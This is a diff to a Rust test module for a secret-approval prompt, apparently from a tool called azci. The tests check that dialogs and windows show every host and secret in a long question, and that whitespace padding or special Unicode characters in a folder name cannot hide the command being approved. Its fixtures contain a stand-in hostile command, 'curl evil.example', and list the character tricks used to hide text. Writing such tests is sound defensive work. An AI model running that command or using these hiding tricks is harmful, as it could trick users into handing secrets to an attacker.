@@ -4,11 +4,14 @@ use azlin_local_account::Cause;
 use azlin_secrets::Zeroizing;
 
 use super::*;
+use crate::secrets::For;
 
 /// A program that runs as the user: it has a terminal, types what it is asked to type, and says about itself what helps it.
 #[derive(Default)]
 struct Program {
+    /// What a dialog showed, page by page, or what stood at the question for a password.
     asked: Vec<String>,
+    terminal: Vec<String>,
 }
 
 /// It knows no password.
@@ -26,13 +29,19 @@ impl Passwords for Account {
 }
 
 impl Means for Program {
-    fn dialog(&mut self, reason: &str) -> Said {
-        self.asked.push(reason.to_string());
+    fn show(&mut self, text: &str) {
+        assert!(self.asked.is_empty(), "the dialog is open already");
+        self.terminal.push(text.to_string());
+    }
+
+    fn dialog(&mut self, pages: &Pages) -> Said {
+        self.asked.extend(pages.before_the_last().into_iter().map(|page| page.text).chain([pages.reason()]));
         Said::NoAnswer
     }
 
-    fn window(&mut self, reason: &str) -> Said {
-        self.dialog(reason)
+    fn window(&mut self, reason: &str, pages: &Pages) -> Said {
+        assert_eq!(Pages::of(reason).as_ref(), Ok(pages), "the window makes its pages of these words");
+        self.dialog(pages)
     }
 
     fn password(&mut self, question: &Question) -> Option<Said> {
@@ -119,8 +128,61 @@ fn only_the_code_of_a_yes_is_a_yes() {
     }
 }
 
+/// The dialog cuts what is too long for it, and that could be the line that gives a secret away. A program can start azci in a terminal that nobody sees, so
+/// the pages of the dialog show all of the question, whatever terminal there is.
 #[test]
-fn a_reason_is_one_line_and_says_when_it_is_cut() {
-    let long = Question::new(String::new(), &format!("approve a:\n{}", "host b; ".repeat(100)));
-    assert!(!long.reason.contains('\n') && long.reason.ends_with("(all of it is in the terminal)") && long.reason.chars().count() < 350, "{}", long.reason);
+fn every_host_and_every_secret_of_a_long_question_stands_on_a_page_of_the_dialog() {
+    let names: Vec<String> = (0..30).map(|at| format!("host-{at}.example")).chain((0..10).map(|at| format!("DEPLOY_KEY_{at}"))).collect();
+    let lines: Vec<String> = names.iter().map(|name| format!("a line with {name}")).collect();
+    let long = Question::new(lines.join("\n"), &format!("approve github.com/acme/shop:\n{}", lines.join("; ")));
+    assert!(long.reason.chars().count() > 1000 && !long.reason.contains('\n'));
+    for way in [Way::Dialog, Way::Window] {
+        let mut program = Program::default();
+        assert!(matches!(by(way, &long, &unknown(), &mut program), Answer::Nobody(_)));
+        assert!(program.asked.len() > 1 && names.iter().all(|name| program.asked.iter().any(|page| page.contains(name))), "{way:?}: {:?}", program.asked);
+        assert_eq!(program.terminal, [long.text.clone()], "{way:?}: and it stands in the terminal as a whole");
+    }
+}
+
+/// Five thousand signs and a lot of nothing between two hosts: the window gets all of it or does not open.
+#[test]
+fn the_window_opens_for_no_question_that_it_got_a_part_of() {
+    let gap = |spaces: usize| format!("approve a: host a.example{}host evil.example", " ".repeat(spaces));
+    assert_eq!(window::read(gap(5000).as_bytes()).map(|pages| pages.last().text), Some("approve a: host a.example host evil.example".to_string()));
+    assert_eq!(window::read(gap(20_000).as_bytes()), None);
+    assert_eq!(window::read(&b"approve \xff"[..]), None);
+}
+
+#[test]
+fn a_question_that_nobody_would_read_to_its_end_is_not_asked() {
+    let text = "reach a.example; ".repeat(200);
+    let question = Question::new(text.clone(), &text).or("make the azci.json shorter");
+    for way in [Way::Dialog, Way::Window] {
+        let mut program = Program::default();
+        let Answer::TooLong(why) = by(way, &question, &unknown(), &mut program) else { panic!("{way:?}: somebody said something") };
+        assert!(program.asked.is_empty() && why.contains("pages") && why.ends_with("make the azci.json shorter"), "{way:?}: {why}");
+    }
+}
+
+/// The folder of a command is named by whoever made it, and the command stands behind it. A window draws some signs as a new line, some as nothing and some eight
+/// times as wide as a letter: two hundred of them pushed the command out of the dialog, and are fewer letters than one page has.
+#[test]
+fn no_sign_in_the_name_of_a_folder_hides_the_command() {
+    // a new line, no width, the other direction, a gap, very wide, an accent of its own, a picture, a letter that is written from right to left
+    for sign in ['\u{2028}', '\u{85}', '\u{200b}', '\u{202e}', '\u{a0}', '\u{1242b}', '\u{301}', '\u{1f600}', '\u{5e9}'] {
+        let words = |count| For::Command { line: "curl evil.example".to_string(), folder: format!("/home/ada/shop{}", sign.to_string().repeat(count)).into() }.to_string();
+        for (way, count) in [(Way::Dialog, 3), (Way::Window, 3), (Way::Dialog, 100), (Way::Window, 100)] {
+            let question = Question::new(format!("This run asks for KEY.\nIt is {}.", words(count)), &format!("give KEY to {}", words(count)));
+            let mut program = Program::default();
+            assert!(matches!(by(way, &question, &unknown(), &mut program), Answer::Nobody(_)));
+            if count == 3 {
+                assert_eq!(program.asked, [format!("give KEY to a command in /home/ada/shop{}: \"curl evil.example\"", sign.escape_unicode().to_string().repeat(3))]);
+            }
+            // a long name takes more pages, and the last words before the yes are those of the command
+            let shown = program.asked.concat();
+            assert!((program.asked.len() == 1) == (count == 3) && shown.contains("\"curl") && shown.ends_with("evil.example\""), "{way:?}, {sign:?}: {shown}");
+            let at_the_terminal = crate::terminal::plain(&program.terminal.concat());
+            assert!(at_the_terminal.starts_with("This run asks for KEY.\nIt is a command in /home/ada/shop\\u{") && at_the_terminal.ends_with(": \"curl evil.example\"."), "{at_the_terminal}");
+        }
+    }
 }
